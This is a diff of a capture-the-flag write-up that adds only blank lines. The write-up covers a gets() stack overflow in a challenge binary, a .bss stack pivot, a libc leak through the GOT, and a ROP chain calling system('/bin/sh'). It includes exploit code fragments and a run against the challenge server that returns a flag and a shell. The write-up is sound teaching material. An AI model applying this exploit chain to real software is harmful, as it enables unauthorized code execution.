@@ -28,6 +28,7 @@ checksec:
               interpreter ./ld-linux-x86-64.so.2, not stripped
 libc.so.6:    GNU C Library (Ubuntu GLIBC 2.39-0ubuntu8.12)</code></pre>
 </div>
+
 The binary ships its own loader and libc, and `RUNPATH` is `.`, so the remote
 almost certainly uses those exact files.
 
@@ -43,6 +44,7 @@ almost certainly uses those exact files.
     printf(<span class="s">"Password '%s' is incorrect!\n"</span>, local_38);
 }</code></pre>
 </div>
+
 Disassembly of the interesting part:
 
 <div class="code">
@@ -58,6 +60,7 @@ Disassembly of the interesting part:
 4011de  leave
 4011df  ret</code></pre>
 </div>
+
 Import list is only `puts`, `printf`, `gets`, `setvbuf`. There is no flag
 function: the goal is a shell, so `system`/`execve` from the provided libc.
 
@@ -78,6 +81,7 @@ Relevant globals:
 0x404008  printf@got      0x404030  stdout  (copy relocation)
 0x404010  gets@got        0x404040  stdin   (copy relocation)</code></pre>
 </div>
+
 ## 3. Vulnerability Analysis
 
 `gets(local_38)` writes without a bound into a 48-byte buffer:
@@ -87,6 +91,7 @@ Relevant globals:
 rbp+0x00  saved rbp        -&gt; offset 0x30
 rbp+0x08  return address   -&gt; offset 0x38</code></pre>
 </div>
+
 No canary, so the saved `rbp` and return address are both attacker data.
 
 The non-obvious primitive is the arbitrary read:
@@ -96,12 +101,14 @@ The non-obvious primitive is the arbitrary read:
   -&gt; rsi = 0x404048-0x30 = 0x404018 = setvbuf@got
   -&gt; printf("%s", *(0x404018))  leaks a libc pointer</code></pre>
 </div>
+
 and the arbitrary write:
 
 <div class="code">
 <pre><code>return to 0x4011b1 with a chosen rbp
   -&gt; rdi = rbp-0x30 -&gt; gets() writes wherever we point it</code></pre>
 </div>
+
 The catch is the stack. `leave` sets `rsp = rbp`, so if `rbp = 0x404048`,
 then `gets`/`printf` run with their stack inside `.bss`. Two consequences:
 
@@ -143,9 +150,11 @@ literal parts of the format string:
 <div class="code">
 <pre><code>Password '&lt;6 bytes&gt;' is incorrect!</code></pre>
 </div>
+
 <div class="code">
 <pre><code>libc.address = u64(raw.ljust(<span class="n">8</span>, b<span class="s">"\x00"</span>)) - libc.sym[<span class="s">"setvbuf"</span>]</code></pre>
 </div>
+
 Validating `libc.address & 0xfff == 0` detects a truncated leak (an embedded
 zero byte) or a libc mismatch. Against the live service the base was
 `0x7f589aa5f000`, confirming the shipped libc:
@@ -155,6 +164,7 @@ zero byte) or a libc mismatch. Against the live service the base was
 pop rdi  0x10f78b  system    0x58750
 /bin/sh  0x1cb42f</code></pre>
 </div>
+
 ## 6. Exploit Development
 
 The ladder is one 3 KB `gets` payload. Offsets are relative to
@@ -166,6 +176,7 @@ put(<span class="n">0x404078</span>, <span class="n">0x404800</span>); put(<span
 put(<span class="n">0x404800</span>, <span class="n">0x404048</span>); put(<span class="n">0x404808</span>, printf_block)
 put(<span class="n">0x404c00</span>, <span class="n">0x404e00</span>); put(<span class="n">0x404c08</span>, gets_block)</code></pre>
 </div>
+
 Walk-through:
 
 <div class="code">
@@ -177,6 +188,7 @@ Walk-through:
          final gets at 0x404dd0, rsp = 0x404c10
          leave -&gt; chain at 0x404e08</code></pre>
 </div>
+
 The final chain must sit above the call stack (`0x404e00+`) so the `gets` and
 `printf` frames do not overwrite it.
 
@@ -284,12 +296,14 @@ final_rbp = <span class="n">0x404e00</span>
     <span class="k">except</span> EOFError:
         io.close()</code></pre>
 </div>
+
 <div class="code">
 <pre><code>$ python3 exploit.py 34.87.191.188 9001 REMOTE
 [+] libc = 0x7f589aa5f000
 NVR{Re72LibC_1s_n0t_s0_E4syyyyy}
 uid=1001(ctf) gid=1001(ctf) groups=1001(ctf)</code></pre>
 </div>
+
 ## 8. Conclusion
 
 The challenge hides its primitive in ordinary-looking code. There is no
